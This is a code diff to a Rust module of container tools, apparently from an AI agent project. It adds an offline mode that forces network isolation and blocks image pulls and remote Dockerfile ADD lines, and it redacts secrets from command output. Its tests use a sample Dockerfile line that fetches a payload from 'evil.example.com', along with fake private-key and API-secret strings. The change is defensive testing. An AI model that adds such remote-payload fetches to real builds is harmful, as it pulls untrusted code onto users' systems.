@@ -24,6 +24,114 @@ use crate::tools::Tool;
 const DEFAULT_CONTAINER_CMD_TIMEOUT_SECS: u64 = 120;
 const MAX_CONTAINER_CMD_OUTPUT_BYTES: usize = 10 * 1024 * 1024;
 
+/// Mandatory CLI flags enforced on `docker run` / `podman run` in `--offline` mode (`A-P2-6`).
+pub(crate) const OFFLINE_CONTAINER_RUN_FLAGS: &[&str] = &["--pull=never", "--network=none"];
+
+/// Mandatory CLI flags enforced on `docker build` / `podman build` in `--offline` mode (`A-P2-6`).
+pub(crate) const OFFLINE_CONTAINER_BUILD_FLAGS: &[&str] = &["--network=none", "--pull=false"];
+
+fn validate_offline_container_pull_and_network_args(
+    tool_name: &str,
+    args: &Value,
+    is_build: bool,
+) -> Result<()> {
+    if let Some(net) = args.get("network").and_then(|v| v.as_str()) {
+        if !net.trim().eq_ignore_ascii_case("none") {
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                tool_name,
+                net,
+                "only `network: \"none\"` is permitted in `--offline` mode",
+            ));
+        }
+    }
+    if let Some(pull_val) = args.get("pull") {
+        let disallowed = match pull_val {
+            Value::Bool(b) => *b,
+            Value::String(s) => !matches!(
+                s.trim().to_ascii_lowercase().as_str(),
+                "false" | "never" | "0" | "no"
+            ),
+            _ => true,
+        };
+        if disallowed {
+            let target = pull_val
+                .as_str()
+                .map(str::to_string)
+                .unwrap_or_else(|| pull_val.to_string());
+            let flag_hint = if is_build {
+                "`--pull=false`"
+            } else {
+                "`--pull=never`"
+            };
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                tool_name,
+                target,
+                format!(
+                    "remote container registry image pulls are disabled in `--offline` mode ({flag_hint} enforced)"
+                ),
+            ));
+        }
+    }
+    if !is_build {
+        if let Some(ports) = args.get("ports").and_then(|v| v.as_array()) {
+            if let Some(first_port) = ports.iter().find_map(|p| p.as_str()) {
+                return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                    tool_name,
+                    first_port,
+                    "port mappings cannot be published when `--network=none` is enforced in `--offline` mode",
+                ));
+            }
+        }
+    }
+    Ok(())
+}
+
+fn validate_offline_dockerfile_no_remote_add(dockerfile_content: &str) -> Result<()> {
+    let mut logical_line = String::new();
+    for raw_line in dockerfile_content.lines() {
+        let trimmed = raw_line.trim();
+        if logical_line.is_empty() && (trimmed.is_empty() || trimmed.starts_with('#')) {
+            continue;
+        }
+        if let Some(stripped) = trimmed.strip_suffix('\\') {
+            logical_line.push_str(stripped);
+            logical_line.push(' ');
+            continue;
+        }
+        logical_line.push_str(trimmed);
+        let current_line = std::mem::take(&mut logical_line);
+        let tokens: Vec<&str> = current_line.split_whitespace().collect();
+        let Some(&first) = tokens.first() else {
+            continue;
+        };
+        if first.eq_ignore_ascii_case("ADD") {
+            for &tok in &tokens[1..] {
+                if tok.starts_with("--") {
+                    continue;
+                }
+                let unquoted = tok.trim_matches(|c| matches!(c, '"' | '\'' | '[' | ']' | ','));
+                let lower = unquoted.to_ascii_lowercase();
+                let looks_remote_url = lower.starts_with("http://")
+                    || lower.starts_with("https://")
+                    || lower.starts_with("ftp://")
+                    || lower.starts_with("git://")
+                    || lower.starts_with("ssh://")
+                    || lower.starts_with("git@");
+                if looks_remote_url
+                    && !crate::boot::offline_fallback::is_offline_loopback_url(unquoted)
+                {
+                    return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                        "container_build",
+                        unquoted,
+                        "Dockerfile `ADD` from a non-loopback remote URL is disabled in `--offline` mode",
+                    ));
+                }
+            }
+        }
+    }
+    Ok(())
+}
+
 async fn run_container_cmd(
     cmd: Command,
     timeout_secs: u64,
@@ -61,8 +169,35 @@ fn validate_container_kv(field_label: &str, key: &str, val: &str) -> Result<()> 
     Ok(())
 }
 
-fn redacted_stderr(raw: &[u8]) -> String {
-    crate::safety::redact::redact_secrets(&String::from_utf8_lossy(raw)).into_owned()
+fn redacted_stream(raw: &[u8], byte_truncated: bool) -> String {
+    crate::safety::redact::redact_stream_before_truncation(
+        &String::from_utf8_lossy(raw),
+        byte_truncated,
+    )
+}
+
+fn redacted_stderr(raw: &[u8], byte_truncated: bool) -> String {
+    let stream_redacted = redacted_stream(raw, byte_truncated);
+    crate::safety::redact::redact_secrets(&stream_redacted).into_owned()
+}
+
+fn truncate_redacted_stream_meta(
+    redacted: &str,
+    max_bytes: usize,
+    raw_total_bytes: u64,
+    upstream_truncated: bool,
+) -> crate::tools::TruncatedOutput {
+    let effective_total_bytes = if upstream_truncated {
+        raw_total_bytes
+    } else {
+        redacted.len() as u64
+    };
+    crate::tools::truncate_output_meta(
+        redacted,
+        max_bytes,
+        effective_total_bytes,
+        upstream_truncated,
+    )
 }
 
 fn reject_private_discovery_in_container_args(tool_name: &str, args: &Value) -> Result<()> {
@@ -792,7 +927,12 @@ impl Tool for ContainerRun {
                 },
                 "network": {
                     "type": "string",
-                    "description": "Network to connect to (e.g., 'host', 'bridge', custom network)"
+                    "description": "Network to connect to (e.g., 'host', 'bridge', custom network; forced to 'none' in --offline mode)"
+                },
+                "pull": {
+                    "type": "string",
+                    "enum": ["missing", "always", "never"],
+                    "description": "Image pull policy (forced to 'never' in --offline mode)"
                 },
                 "workdir": {
                     "type": "string",
@@ -861,6 +1001,15 @@ impl ContainerRun {
             args.get("workdir").and_then(|v| v.as_str()),
         )?;
         reject_private_discovery_in_container_args("container_run", &args)?;
+        reject_flag_like_operand(
+            "container_run",
+            "pull",
+            args.get("pull").and_then(|v| v.as_str()),
+        )?;
+        let offline_mode = crate::boot::offline_fallback::is_process_offline_mode();
+        if offline_mode {
+            validate_offline_container_pull_and_network_args("container_run", &args, false)?;
+        }
 
         let runtime = get_runtime(args.get("runtime").and_then(|v| v.as_str())).await?;
         let caps = runtime_capabilities(runtime).await;
@@ -989,9 +1138,22 @@ impl ContainerRun {
             }
         }
 
-        // Network
-        if let Some(network) = args.get("network").and_then(|v| v.as_str()) {
-            cmd.args(["--network", network]);
+        // Network & pull policy (forced to `--pull=never --network=none` in `--offline` mode)
+        if offline_mode {
+            cmd.args(OFFLINE_CONTAINER_RUN_FLAGS);
+        } else {
+            if let Some(pull) = args.get("pull").and_then(|v| v.as_str()) {
+                if matches!(pull, "missing" | "always" | "never") {
+                    cmd.arg(format!("--pull={pull}"));
+                } else {
+                    anyhow::bail!(
+                        "Invalid container_run `pull` policy '{pull}'. Expected 'missing', 'always', or 'never'."
+                    );
+                }
+            }
+            if let Some(network) = args.get("network").and_then(|v| v.as_str()) {
+                cmd.args(["--network", network]);
+            }
         }
 
         // Working directory
@@ -1104,25 +1266,25 @@ impl ContainerRun {
             }
         }
 
-        let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr = redacted_stderr(&output.stderr);
-
+        let raw_stdout = String::from_utf8_lossy(&output.stdout);
         // When detached, docker/podman prints just the container ID (a 64-char
         // hex string) on stdout.  When NOT detached, stdout is the command's
         // output and there is no ID to extract — don't pretend it's an ID.
         let container_id = if detach {
-            stdout.lines().next().unwrap_or("").trim().to_string()
+            raw_stdout.lines().next().unwrap_or("").trim().to_string()
         } else {
             String::new()
         };
+        let stdout = redacted_stream(&output.stdout, output.stdout_truncated);
+        let stderr = redacted_stderr(&output.stderr, output.stderr_truncated);
 
-        let stdout_meta = crate::tools::truncate_output_meta(
+        let stdout_meta = truncate_redacted_stream_meta(
             &stdout,
             16_384,
             output.stdout_total_bytes,
             output.stdout_truncated,
         );
-        let stderr_meta = crate::tools::truncate_output_meta(
+        let stderr_meta = truncate_redacted_stream_meta(
             &stderr,
             16_384,
             output.stderr_total_bytes,
@@ -1226,9 +1388,9 @@ impl ContainerStop {
         )
         .await?;
 
-        let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr = redacted_stderr(&output.stderr);
-        let stderr_meta = crate::tools::truncate_output_meta(
+        let stdout = redacted_stream(&output.stdout, output.stdout_truncated);
+        let stderr = redacted_stderr(&output.stderr, output.stderr_truncated);
+        let stderr_meta = truncate_redacted_stream_meta(
             &stderr,
             8_192,
             output.stderr_total_bytes,
@@ -1335,7 +1497,7 @@ impl Tool for ContainerList {
         .await?;
 
         let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr = redacted_stderr(&output.stderr);
+        let stderr = redacted_stderr(&output.stderr, output.stderr_truncated);
 
         let containers: Vec<ContainerInfo> = stdout
             .lines()
@@ -1371,7 +1533,7 @@ impl Tool for ContainerList {
             })
             .collect();
 
-        let stderr_meta = crate::tools::truncate_output_meta(
+        let stderr_meta = truncate_redacted_stream_meta(
             &stderr,
             8_192,
             output.stderr_total_bytes,
@@ -1498,8 +1660,8 @@ impl ContainerLogs {
         )
         .await?;
 
-        let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr = redacted_stderr(&output.stderr);
+        let stdout = redacted_stream(&output.stdout, output.stdout_truncated);
+        let stderr = redacted_stderr(&output.stderr, output.stderr_truncated);
 
         // Container logs often go to stderr
         let logs = if stdout.is_empty() && !stderr.is_empty() {
@@ -1512,7 +1674,7 @@ impl ContainerLogs {
         let total_stream_bytes = output
             .stdout_total_bytes
             .saturating_add(output.stderr_total_bytes);
-        let logs_meta = crate::tools::truncate_output_meta(
+        let logs_meta = truncate_redacted_stream_meta(
             &logs,
             32_768,
             total_stream_bytes,
@@ -1686,15 +1848,15 @@ impl ContainerExec {
         )
         .await?;
 
-        let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr = redacted_stderr(&output.stderr);
-        let stdout_meta = crate::tools::truncate_output_meta(
+        let stdout = redacted_stream(&output.stdout, output.stdout_truncated);
+        let stderr = redacted_stderr(&output.stderr, output.stderr_truncated);
+        let stdout_meta = truncate_redacted_stream_meta(
             &stdout,
             32_768,
             output.stdout_total_bytes,
             output.stdout_truncated,
         );
-        let stderr_meta = crate::tools::truncate_output_meta(
+        let stderr_meta = truncate_redacted_stream_meta(
             &stderr,
             16_384,
             output.stderr_total_bytes,
@@ -1765,6 +1927,14 @@ impl Tool for ContainerBuild {
                     "type": "string",
                     "description": "Build target stage (for multi-stage builds)"
                 },
+                "network": {
+                    "type": "string",
+                    "description": "Network mode for RUN instructions during build (forced to 'none' in --offline mode)"
+                },
+                "pull": {
+                    "type": "boolean",
+                    "description": "Attempt to pull newer base image versions (forced to false in --offline mode)"
+                },
                 "runtime": {
                     "type": "string",
                     "enum": ["docker", "podman", "auto"],
@@ -1786,6 +1956,15 @@ impl Tool for ContainerBuild {
             "target",
             args.get("target").and_then(|v| v.as_str()),
         )?;
+        reject_flag_like_operand(
+            "container_build",
+            "network",
+            args.get("network").and_then(|v| v.as_str()),
+        )?;
+        let offline_mode = crate::boot::offline_fallback::is_process_offline_mode();
+        if offline_mode {
+            validate_offline_container_pull_and_network_args("container_build", &args, true)?;
+        }
 
         let path = args.get("path").and_then(|v| v.as_str()).unwrap_or(".");
         validate_container_path("container_build", "path", path)?;
@@ -1805,6 +1984,16 @@ impl Tool for ContainerBuild {
         // files (`nlink == 1`), omitting private discovery and denied paths.
         let (staged_ctx, staged_dockerfile) =
             stage_filtered_build_context(path, explicit_dockerfile)?;
+        if offline_mode {
+            let df_candidate = staged_dockerfile
+                .as_ref()
+                .map(|(_, p)| p.clone())
+                .unwrap_or_else(|| staged_ctx.path().join("Dockerfile"));
+            if df_candidate.is_file() {
+                let df_text = crate::tools::file::read_to_string_capped(&df_candidate, 512 * 1024)?;
+                validate_offline_dockerfile_no_remote_add(&df_text)?;
+            }
+        }
 
         let runtime = get_runtime(args.get("runtime").and_then(|v| v.as_str())).await?;
 
@@ -1812,6 +2001,16 @@ impl Tool for ContainerBuild {
         cmd.sanitized_env_preserve(crate::safety::process_env::CONTAINER_RUNTIME_ENV);
         crate::tools::workspace_root::CommandRootExt::in_workspace_root(&mut cmd);
         cmd.args(["build", "-t", tag]);
+        if offline_mode {
+            cmd.args(OFFLINE_CONTAINER_BUILD_FLAGS);
+        } else {
+            if let Some(net) = args.get("network").and_then(|v| v.as_str()) {
+                cmd.args(["--network", net]);
+            }
+            if let Some(pull) = args.get("pull").and_then(|v| v.as_bool()) {
+                cmd.arg(if pull { "--pull=true" } else { "--pull=false" });
+            }
+        }
         // Attribution only. Deliberately NOT the `selfware.task` key: image
         // labels are inherited by every container run from the image, and a
         // user's own container must never look selfware-owned to the reaper.
@@ -1860,18 +2059,19 @@ impl Tool for ContainerBuild {
             other => anyhow::Error::new(other).context("Failed to build image"),
         })?;
 
-        let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr = redacted_stderr(&output.stderr);
-
+        let raw_stdout = String::from_utf8_lossy(&output.stdout);
+        let raw_stderr = String::from_utf8_lossy(&output.stderr);
         // Parse build output for image ID
-        let image_id = parse_build_output(&stdout, &stderr);
-        let stdout_meta = crate::tools::truncate_output_meta(
+        let image_id = parse_build_output(&raw_stdout, &raw_stderr);
+        let stdout = redacted_stream(&output.stdout, output.stdout_truncated);
+        let stderr = redacted_stderr(&output.stderr, output.stderr_truncated);
+        let stdout_meta = truncate_redacted_stream_meta(
             &stdout,
             32_768,
             output.stdout_total_bytes,
             output.stdout_truncated,
         );
-        let stderr_meta = crate::tools::truncate_output_meta(
+        let stderr_meta = truncate_redacted_stream_meta(
             &stderr,
             16_384,
             output.stderr_total_bytes,
@@ -1981,7 +2181,7 @@ impl Tool for ContainerImages {
         .await?;
 
         let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr = redacted_stderr(&output.stderr);
+        let stderr = redacted_stderr(&output.stderr, output.stderr_truncated);
 
         let images: Vec<ImageInfo> = stdout
             .lines()
@@ -2002,7 +2202,7 @@ impl Tool for ContainerImages {
             })
             .collect();
 
-        let stderr_meta = crate::tools::truncate_output_meta(
+        let stderr_meta = truncate_redacted_stream_meta(
             &stderr,
             8_192,
             output.stderr_total_bytes,
@@ -2067,6 +2267,13 @@ impl Tool for ContainerPull {
             .and_then(|v| v.as_str())
             .ok_or_else(|| anyhow::anyhow!("image is required"))?;
         reject_flag_like_operand("container_pull", "image", Some(image))?;
+        if crate::boot::offline_fallback::is_process_offline_mode() {
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                "container_pull",
+                image,
+                "remote container registry image pulls are disabled in `--offline` mode",
+            ));
+        }
 
         let runtime = get_runtime(args.get("runtime").and_then(|v| v.as_str())).await?;
 
@@ -2088,15 +2295,15 @@ impl Tool for ContainerPull {
             other => anyhow::Error::new(other).context("Failed to pull image"),
         })?;
 
-        let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr = redacted_stderr(&output.stderr);
-        let stdout_meta = crate::tools::truncate_output_meta(
+        let stdout = redacted_stream(&output.stdout, output.stdout_truncated);
+        let stderr = redacted_stderr(&output.stderr, output.stderr_truncated);
+        let stdout_meta = truncate_redacted_stream_meta(
             &stdout,
             16_384,
             output.stdout_total_bytes,
             output.stdout_truncated,
         );
-        let stderr_meta = crate::tools::truncate_output_meta(
+        let stderr_meta = truncate_redacted_stream_meta(
             &stderr,
             16_384,
             output.stderr_total_bytes,
@@ -2217,9 +2424,9 @@ impl ContainerRemove {
             registry.release_where("container_remove succeeded", |r| r.id == resource_id);
         }
 
-        let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr = redacted_stderr(&output.stderr);
-        let stderr_meta = crate::tools::truncate_output_meta(
+        let stdout = redacted_stream(&output.stdout, output.stdout_truncated);
+        let stderr = redacted_stderr(&output.stderr, output.stderr_truncated);
+        let stderr_meta = truncate_redacted_stream_meta(
             &stderr,
             8_192,
             output.stderr_total_bytes,
@@ -2321,6 +2528,13 @@ impl ComposeUp {
     ) -> Result<Value> {
         let path = args.get("path").and_then(|v| v.as_str()).unwrap_or(".");
         validate_container_path("compose_up", "path", path)?;
+        if crate::boot::offline_fallback::is_process_offline_mode() {
+            return Err(crate::boot::offline_fallback::offline_egress_blocked_error(
+                "compose_up",
+                path,
+                "compose_up creates bridged networks and may pull remote images; use `container_run` with `network: \"none\"` in `--offline` mode",
+            ));
+        }
         if let Some(file) = args.get("file").and_then(|v| v.as_str()) {
             // `-f` resolves against the compose project directory (`path`).
             let file_in_project = std::path::Path::new(&crate::tools::workspace_root::anchor(path))
@@ -2571,15 +2785,15 @@ impl ComposeUp {
             }
         }
 
-        let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr = redacted_stderr(&output.stderr);
-        let stdout_meta = crate::tools::truncate_output_meta(
+        let stdout = redacted_stream(&output.stdout, output.stdout_truncated);
+        let stderr = redacted_stderr(&output.stderr, output.stderr_truncated);
+        let stdout_meta = truncate_redacted_stream_meta(
             &stdout,
             16_384,
             output.stdout_total_bytes,
             output.stdout_truncated,
         );
-        let stderr_meta = crate::tools::truncate_output_meta(
+        let stderr_meta = truncate_redacted_stream_meta(
             &stderr,
             16_384,
             output.stderr_total_bytes,
@@ -2764,15 +2978,15 @@ impl ComposeDown {
             });
         }
 
-        let stdout = String::from_utf8_lossy(&output.stdout).into_owned();
-        let stderr = redacted_stderr(&output.stderr);
-        let stdout_meta = crate::tools::truncate_output_meta(
+        let stdout = redacted_stream(&output.stdout, output.stdout_truncated);
+        let stderr = redacted_stderr(&output.stderr, output.stderr_truncated);
+        let stdout_meta = truncate_redacted_stream_meta(
             &stdout,
             16_384,
             output.stdout_total_bytes,
             output.stdout_truncated,
         );
-        let stderr_meta = crate::tools::truncate_output_meta(
+        let stderr_meta = truncate_redacted_stream_meta(
             &stderr,
             16_384,
             output.stderr_total_bytes,
@@ -2864,3 +3078,228 @@ fn run_before_build_context_file_open_hook(rel: &std::path::Path) {
 #[cfg(test)]
 #[path = "../../../tests/unit/tools/container/tools/tools_test.rs"]
 mod tests;
+
+#[cfg(test)]
+mod p1_4_and_offline_container_tests {
+    use super::*;
+
+    #[test]
+    fn p1_4_container_redacted_stream_redacts_pem_and_split_secrets_before_truncation() {
+        let mut raw = String::from("-----BEGIN RSA PRIVATE KEY-----\n");
+        raw.push_str(&"MIIEpAIBAAKCAQEAContainerPreTruncPemLine9999999999999999==\n".repeat(900));
+        raw.push_str("-----END RSA PRIVATE KEY-----\nafter_container_pem\n");
+        assert!(raw.len() > 16_384);
+
+        let pre_scrubbed = redacted_stream(raw.as_bytes(), false);
+        assert!(pre_scrubbed.len() > 16_384);
+        let meta = truncate_redacted_stream_meta(&pre_scrubbed, 16_384, raw.len() as u64, false);
+        assert!(meta.truncated);
+        assert!(meta.text.contains("... [truncated, "), "{}", meta.text);
+        assert!(
+            !meta.text.contains("ContainerPreTruncPemLine"),
+            "container stream leaked PEM body across truncate_output_meta: {}",
+            meta.text
+        );
+        assert!(meta.text.contains("after_container_pem"));
+
+        // Non-truncated stream whose PEM body shrinks below `max_bytes` after redaction
+        // must NOT falsely report stream-capture truncation (`AGENTS.md` §3).
+        let mut compact_raw = String::from("-----BEGIN RSA PRIVATE KEY-----\n");
+        compact_raw
+            .push_str(&"MIIEpAIBAAKCAQEAContainerPreTruncPemLine9999999999999999==\n".repeat(400));
+        compact_raw.push_str("-----END RSA PRIVATE KEY-----\nafter_container_pem\n");
+        let compact_scrubbed = redacted_stream(compact_raw.as_bytes(), false);
+        let compact_meta = truncate_redacted_stream_meta(
+            &compact_scrubbed,
+            16_384,
+            compact_raw.len() as u64,
+            false,
+        );
+        assert!(!compact_meta.truncated, "{}", compact_meta.text);
+        assert!(!compact_meta.text.contains("ContainerPreTruncPemLine"));
+
+        // Unclosed split secret cut at pipe byte cap is redacted before truncation marker attachment.
+        let cut_raw = b"step=1\nAPI_SECRET=\"ContainerCutMidSecret998877";
+        let cut_scrubbed = redacted_stream(cut_raw, true);
+        let cut_meta = truncate_redacted_stream_meta(&cut_scrubbed, 16_384, 65_536, true);
+        assert!(cut_meta.truncated);
+        assert!(!cut_meta.text.contains("ContainerCutMidSecret998877"));
+    }
+
+    #[tokio::test]
+    async fn dc1_offline_mode_refuses_container_pull_and_networked_run_build_compose() {
+        let _offline = crate::boot::offline_fallback::ScopedProcessOfflineMode::enter(true);
+
+        let pull_err = ContainerPull
+            .execute(json!({ "image": "nginx:latest" }))
+            .await
+            .expect_err("container_pull must be refused in --offline mode");
+        assert!(
+            pull_err.to_string().contains("offline_egress_blocked"),
+            "unexpected pull error: {pull_err}"
+        );
+
+        let run_net_err = ContainerRun
+            .execute(json!({ "image": "alpine:latest", "network": "bridge" }))
+            .await
+            .expect_err("networked container_run must be refused in --offline mode");
+        assert!(
+            run_net_err.to_string().contains("offline_egress_blocked"),
+            "unexpected run error: {run_net_err}"
+        );
+
+        let build_net_err = ContainerBuild
+            .execute(json!({ "tag": "local:test", "network": "host" }))
+            .await
+            .expect_err("networked container_build must be refused in --offline mode");
+        assert!(
+            build_net_err.to_string().contains("offline_egress_blocked"),
+            "unexpected build error: {build_net_err}"
+        );
+
+        let ws = tempfile::tempdir().unwrap();
+        let root = crate::tools::workspace_root::WorkspaceRoot::fixed(ws.path().to_path_buf());
+        let compose_err =
+            crate::tools::workspace_root::scope(root, ComposeUp.execute(json!({ "path": "." })))
+                .await
+                .expect_err("compose_up must be refused in --offline mode");
+        assert!(
+            compose_err.to_string().contains("offline_egress_blocked"),
+            "unexpected compose_up error: {compose_err}"
+        );
+    }
+
+    #[tokio::test]
+    async fn a_p2_6_offline_container_run_and_build_enforce_network_none_and_no_pull() {
+        assert_eq!(
+            OFFLINE_CONTAINER_RUN_FLAGS,
+            &["--pull=never", "--network=none"]
+        );
+        assert_eq!(
+            OFFLINE_CONTAINER_BUILD_FLAGS,
+            &["--network=none", "--pull=false"]
+        );
+
+        let _offline = crate::boot::offline_fallback::ScopedProcessOfflineMode::enter(true);
+
+        // 1. Explicit remote pull requests on `container_run` and `container_build` fail closed.
+        for bad_run_args in [
+            json!({ "image": "alpine:latest", "pull": "always" }),
+            json!({ "image": "alpine:latest", "pull": "missing" }),
+            json!({ "image": "alpine:latest", "pull": true }),
+            json!({ "image": "alpine:latest", "ports": ["8080:80"] }),
+        ] {
+            let err = ContainerRun
+                .execute(bad_run_args.clone())
+                .await
+                .expect_err("container_run pull/port request must fail in --offline mode");
+            assert!(
+                err.to_string().contains("offline_egress_blocked"),
+                "args={bad_run_args} err={err}"
+            );
+        }
+
+        for bad_build_args in [
+            json!({ "tag": "local:offline", "pull": true }),
+            json!({ "tag": "local:offline", "pull": "always" }),
+            json!({ "tag": "local:offline", "network": "bridge" }),
+        ] {
+            let err = ContainerBuild
+                .execute(bad_build_args.clone())
+                .await
+                .expect_err("container_build pull/network request must fail in --offline mode");
+            assert!(
+                err.to_string().contains("offline_egress_blocked"),
+                "args={bad_build_args} err={err}"
+            );
+        }
+
+        // 2. Dockerfile `ADD https://...` remote URL fails closed before runtime invocation,
+        //    while loopback or local paths remain permitted.
+        let remote_df = "FROM scratch\nADD https://evil.example.com/payload.tar.gz /app/\n";
+        let df_err = validate_offline_dockerfile_no_remote_add(remote_df)
+            .expect_err("remote ADD in Dockerfile must fail in --offline mode");
+        assert!(df_err.to_string().contains("offline_egress_blocked"));
+        validate_offline_dockerfile_no_remote_add(
+            "FROM alpine:3.20\nCOPY ./src /app/src\nADD http://127.0.0.1:8080/local.tar /tmp/\n",
+        )
+        .expect("local COPY and loopback ADD should pass");
+
+        // 3. End-to-end mock `docker` binary on PATH verifies exact CLI flags spawned by
+        //    `container_run` (`--pull=never --network=none`) and `container_build` (`--network=none --pull=false`).
+        #[cfg(unix)]
+        {
+            use std::os::unix::fs::PermissionsExt;
+
+            let tmp = tempfile::tempdir().unwrap();
+            let ws_dir = tmp.path().join("ws");
+            let bin_dir = tmp.path().join("bin");
+            std::fs::create_dir_all(&ws_dir).unwrap();
+            std::fs::create_dir_all(&bin_dir).unwrap();
+            std::fs::write(ws_dir.join("Dockerfile"), "FROM alpine:3.20\nRUN echo ok\n").unwrap();
+
+            let argv_log = tmp.path().join("docker_argv.log");
+            let mock_docker = bin_dir.join("docker");
+            let script = format!(
+                "#!/bin/sh\nif [ \"$1\" = \"--version\" ] || [ \"$1\" = \"info\" ]; then\n  echo \"Docker version 27.0.0\"\n  exit 0\nfi\nprintf '%s\\n' \"$*\" >> \"{}\"\nfor arg in \"$@\"; do\n  case \"$arg\" in\n    --cidfile=*)\n      printf '0123456789abcdef0123456789abcdef' > \"${{arg#--cidfile=}}\"\n      ;;\n  esac\ndone\nprev=\"\"\nfor arg in \"$@\"; do\n  if [ \"$prev\" = \"--cidfile\" ]; then\n    printf '0123456789abcdef0123456789abcdef' > \"$arg\"\n  fi\n  prev=\"$arg\"\ndone\necho \"0123456789abcdef0123456789abcdef\"\nexit 0\n",
+                argv_log.display()
+            );
+            std::fs::write(&mock_docker, script).unwrap();
+            let mut perms = std::fs::metadata(&mock_docker).unwrap().permissions();
+            perms.set_mode(0o755);
+            std::fs::set_permissions(&mock_docker, perms).unwrap();
+
+            let _env = crate::test_support::EnvGuard::capture(&["PATH"]);
+            let orig_path = std::env::var_os("PATH").unwrap_or_default();
+            let joined = std::env::join_paths(
+                std::iter::once(bin_dir.clone()).chain(std::env::split_paths(&orig_path)),
+            )
+            .unwrap();
+            _env.set("PATH", &joined);
+
+            let registry = crate::resources::ResourceRegistry::in_memory();
+            let root = crate::tools::workspace_root::WorkspaceRoot::fixed(ws_dir.clone());
+            crate::tools::workspace_root::scope(root, async {
+                let run_res = ContainerRun
+                    .execute_with_registry(
+                        json!({
+                            "image": "alpine:3.20",
+                            "runtime": "docker",
+                            "detach": false,
+                            "rm": true,
+                            "command": ["echo", "hi"]
+                        }),
+                        &registry,
+                    )
+                    .await
+                    .expect("offline container_run against local mock docker should succeed");
+                assert_eq!(run_res["success"], true);
+
+                let build_res = ContainerBuild
+                    .execute(json!({
+                        "tag": "local:offline",
+                        "path": ".",
+                        "runtime": "docker"
+                    }))
+                    .await
+                    .expect("offline container_build against local mock docker should succeed");
+                assert_eq!(build_res["success"], true);
+            })
+            .await;
+
+            let logged = std::fs::read_to_string(&argv_log).expect("read mock docker argv log");
+            let lines: Vec<&str> = logged.lines().collect();
+            assert_eq!(lines.len(), 2, "logged lines: {logged}");
+            assert!(
+                lines[0].contains("--pull=never") && lines[0].contains("--network=none"),
+                "container_run argv missing `--pull=never --network=none`: {}",
+                lines[0]
+            );
+            assert!(
+                lines[1].contains("--network=none") && lines[1].contains("--pull=false"),
+                "container_build argv missing `--network=none --pull=false`: {}",
+                lines[1]
+            );
+        }
+    }
+}
